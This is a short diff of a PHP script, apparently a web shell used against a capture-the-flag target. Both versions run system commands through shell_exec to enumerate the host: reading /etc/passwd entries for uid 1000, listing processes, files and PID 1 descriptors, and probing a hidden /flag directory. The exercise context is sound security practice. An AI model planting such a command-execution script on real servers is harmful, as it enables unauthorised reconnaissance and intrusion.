@@ -1,13 +1,13 @@
 <?php
-echo "=== LALALA.SH ===\n";
-echo file_get_contents('/opt/src/lalala.sh');
+echo "=== USUARIO 1000 ===\n";
+echo shell_exec("getent passwd 1000 2>&1");
 
-echo "\n=== PROCESOS HIJOS DE PID 1 ===\n";
-echo shell_exec("ps --ppid 1 -o pid,user,stat,args");
+echo "\n=== PROCESOS UID 1000 ===\n";
+echo shell_exec("ps -eo uid,gid,pid,ppid,stat,args | awk '$1 == 1000'");
 
-echo "\n=== DESCRIPTORES DE PID 1 ===\n";
-echo shell_exec("ls -l /proc/1/fd 2>&1");
+echo "\n=== ARCHIVOS UID 1000 EN /OPT Y /TMP ===\n";
+echo shell_exec("find /opt /tmp -uid 1000 -ls 2>&1");
 
-echo "\n=== DIRECTORIO FLAG ===\n";
-echo shell_exec("ls -la /flag/");
+echo "\n=== PERMISOS DEL DIRECTORIO ALEATORIO ===\n";
+echo shell_exec("stat /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4");
 ?>
